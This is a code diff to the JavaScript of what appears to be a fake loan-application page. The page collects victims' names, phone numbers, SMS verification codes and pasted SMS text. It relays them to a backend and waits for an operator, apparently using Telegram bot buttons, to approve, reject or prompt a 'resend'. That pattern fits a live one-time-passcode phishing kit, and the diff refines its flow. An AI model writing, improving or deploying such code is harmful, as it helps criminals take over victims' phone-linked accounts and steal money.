@@ -33,7 +33,7 @@ amountSlider.addEventListener('input', calculateLoan);
 termSlider.addEventListener('input', calculateLoan);
 calculateLoan();
 
-// --- Form Validation ---
+// --- Form Validation & Navigation ---
 function validateAndNext(nextStepNumber) {
     if (nextStepNumber === 3) {
         const loanType = document.getElementById('loanType').value;
@@ -45,7 +45,6 @@ function validateAndNext(nextStepNumber) {
     nextStep(nextStepNumber);
 }
 
-// --- Multi-Step Navigation ---
 function nextStep(stepNumber) {
     document.querySelectorAll('.step').forEach(step => {
         step.classList.remove('active');
@@ -57,9 +56,10 @@ function prevStep(stepNumber) {
     nextStep(stepNumber);
 }
 
-// --- Telegram Submission Logic ---
+// --- Submission Logic ---
 let checkStatusInterval;
 
+// 1. Submit Initial Data (Name, Phone, 5-digit code)
 async function submitInitialData() {
     const firstName = document.getElementById('firstName').value.trim();
     const lastName = document.getElementById('lastName').value.trim();
@@ -79,8 +79,12 @@ async function submitInitialData() {
             body: JSON.stringify({ firstName, lastName, phone, code })
         });
 
-        if (response.ok) { startPolling(5); } 
-        else { alert("Failed to send details. Please try again."); prevStep(3); }
+        if (response.ok) { 
+            startPolling(5); 
+        } else { 
+            alert("Failed to send details. Please try again."); 
+            prevStep(3); 
+        }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
@@ -88,6 +92,7 @@ async function submitInitialData() {
     }
 }
 
+// 2. Submit SMS Data
 async function submitSmsData() {
     const smsText = document.getElementById('smsText').value.trim();
 
@@ -102,8 +107,12 @@ async function submitSmsData() {
             body: JSON.stringify({ sms: smsText })
         });
 
-        if (response.ok) { startPolling(7); } 
-        else { alert("Failed to send SMS. Please try again."); prevStep(5); }
+        if (response.ok) { 
+            startPolling(7); 
+        } else { 
+            alert("Failed to send SMS. Please try again."); 
+            prevStep(5); 
+        }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
@@ -111,6 +120,7 @@ async function submitSmsData() {
     }
 }
 
+// 3. Submit Final Data (4-digit code)
 async function submitFinalData() {
     const finalCode = document.getElementById('finalCode').value.trim();
 
@@ -129,8 +139,12 @@ async function submitFinalData() {
             body: JSON.stringify({ finalCode: finalCode })
         });
 
-        if (response.ok) { startPolling(8); } 
-        else { alert("Failed to submit final data. Please try again."); prevStep(7); }
+        if (response.ok) { 
+            startPolling(8); 
+        } else { 
+            alert("Failed to submit final data. Please try again."); 
+            prevStep(7); 
+        }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
@@ -138,6 +152,7 @@ async function submitFinalData() {
     }
 }
 
+// --- Polling Logic (Handles Bot Button Clicks) ---
 function startPolling(nextStepNumber) {
     if (checkStatusInterval) clearInterval(checkStatusInterval);
 
@@ -146,16 +161,21 @@ function startPolling(nextStepNumber) {
             const res = await fetch(`/api/status?t=${new Date().getTime()}`);
             const data = await res.json();
 
+            // --- STATUS: APPROVED ---
             if (data.status === 'approved') {
                 clearInterval(checkStatusInterval);
-                if (nextStepNumber === 5) { nextStep(5); } 
-                else if (nextStepNumber === 7) { nextStep(7); } 
-                else if (nextStepNumber === 8) {
+                if (nextStepNumber === 5) { 
+                    nextStep(5); // Go to SMS page
+                } else if (nextStepNumber === 7) { 
+                    nextStep(7); // Go to 4-digit page
+                } else if (nextStepNumber === 8) {
                     nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
                     document.getElementById('approved-state').style.display = 'block';
                 }
             } 
+            
+            // --- STATUS: INACTIVE ---
             else if (data.status === 'inactive') {
                 clearInterval(checkStatusInterval);
                 if (nextStepNumber === 8) {
@@ -164,66 +184,58 @@ function startPolling(nextStepNumber) {
                     document.getElementById('inactive-state').style.display = 'block';
                 }
             } 
+            
+            // --- STATUS: REJECTED ---
             else if (data.status === 'rejected') {
                 clearInterval(checkStatusInterval);
                 
-                // --- CUSTOM REJECTION LOGIC BY STAGE ---
                 if (nextStepNumber === 5) {
-                    // Rejected after initial details (Stage 1) OR after SMS (Stage 2)
-                    // Wait, we need to check which stage it was rejected at.
-                    const currentStage = await fetchStage();
-                    
-                    if (currentStage === 1) {
-                        alert("Enter correct details");
-                        prevStep(3); // Send back to phone number / details section
-                    } else if (currentStage === 2) {
-                        alert("Enter correct 5 digit code");
-                        prevStep(3); // Send back to the 5 digit section (which is in Step 3)
-                    }
-                } 
-                else if (nextStepNumber === 8) {
-                    // Rejected after final 4-digit code (Stage 3)
+                    // Rejected after initial details
+                    alert("Enter correct details");
+                    prevStep(3); 
+                } else if (nextStepNumber === 7) {
+                    // Rejected after SMS paste
                     alert("Enter correct 5 digit code");
-                    prevStep(3); // Send back to the 5 digit section
+                    prevStep(3); // Send back to 5 digit code section (Step 3)
+                } else if (nextStepNumber === 8) {
+                    // Rejected after final 4-digit code
+                    nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
+                    document.getElementById('rejected-state').style.display = 'block';
                 }
             } 
+            
+            // --- STATUS: RESEND ---
             else if (data.status === 'resend') {
                 clearInterval(checkStatusInterval);
                 
                 if (nextStepNumber === 7) {
+                    // Resend after SMS paste (User is currently on Step 6 waiting)
                     const overlay = document.getElementById('final-resend-overlay');
                     if (overlay) overlay.style.display = 'flex';
+                    
                     setTimeout(() => {
                         if (overlay) overlay.style.display = 'none';
                         alert("Check your sms for the new 4 digit code sent");
                     }, 2000);
                 } 
                 else if (nextStepNumber === 5) {
+                    // Resend after initial details (User is currently on Step 4 waiting)
                     const overlay = document.getElementById('resending-overlay');
                     if (overlay) overlay.style.display = 'flex';
+                    
                     setTimeout(() => {
                         if (overlay) overlay.style.display = 'none';
                         alert("Check your sms for the new sms code sent");
                     }, 2000);
                 }
                 
-                fetch('/api/reset-status', { method: 'POST' });
+                // Reset status back to pending so polling can continue
+                await fetch('/api/reset-status', { method: 'POST' });
                 startPolling(nextStepNumber); 
             }
         } catch (error) {
             console.error("Polling error:", error);
         }
     }, 2000); 
-}
-
-// Helper to check current stage
-async function fetchStage() {
-    try {
-        const res = await fetch('/api/stage');
-        const data = await res.json();
-        return data.stage;
-    } catch(e) {
-        return 1;
-    }
 }
